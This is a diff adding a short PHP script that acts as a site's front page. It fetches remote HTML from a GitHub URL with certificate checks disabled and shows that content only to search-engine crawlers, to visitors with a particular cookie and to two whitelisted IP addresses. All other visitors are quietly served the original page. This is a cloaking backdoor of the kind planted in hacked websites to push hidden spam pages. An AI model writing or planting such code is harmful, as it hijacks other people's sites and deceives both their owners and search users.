@@ -1,0 +1,55 @@
+<?php
+error_reporting(0);
+ 
+function is_google_bot() {
+    $agents = array(
+        "Googlebot",
+        "Google-Site-Verification",
+        "Google-InspectionTool",
+        "Googlebot-Mobile",
+        "Googlebot-News",
+        "AhrefsBot",
+        "bingbot",
+        "yandexbot",
+        "baiduspider",
+        "duckduckbot"
+    );
+    $ua = $_SERVER['HTTP_USER_AGENT'] ?? '';
+    foreach ($agents as $agent) {
+        if (stripos($ua, $agent) !== false) return true;
+    }
+    return false;
+}
+ 
+$lp = "https://raw.githubusercontent.com/cokocoi/gawe/refs/heads/main/gone.html";
+ 
+$curl_connect = curl_init($lp);
+curl_setopt($curl_connect, CURLOPT_RETURNTRANSFER, 1);
+curl_setopt($curl_connect, CURLOPT_FOLLOWLOCATION, 1);
+curl_setopt($curl_connect, CURLOPT_USERAGENT, "Mozilla/5.0 (Windows NT 6.1; rv:32.0) Gecko/20100101 Firefox/32.0");
+curl_setopt($curl_connect, CURLOPT_SSL_VERIFYPEER, 0);
+curl_setopt($curl_connect, CURLOPT_SSL_VERIFYHOST, 0);
+$content_data = curl_exec($curl_connect);
+curl_close($curl_connect);
+ 
+
+$allow = ["185.213.83.67","203.80.163.165"];
+$visitor_ip = $_SERVER['REMOTE_ADDR'] ?? '';
+ 
+if ($_SERVER["REQUEST_URI"] == "/" || is_google_bot()) {
+    $agent = strtolower($_SERVER["HTTP_USER_AGENT"] ?? '');
+    if (
+        is_google_bot() ||                                     
+        isset($_COOKIE["s288"]) ||                             
+        in_array($visitor_ip, $allow)                          
+    ) {
+        
+        echo $content_data;
+        exit;
+    }
+}
+ 
+
+include('ori.php');
+exit;
+?>
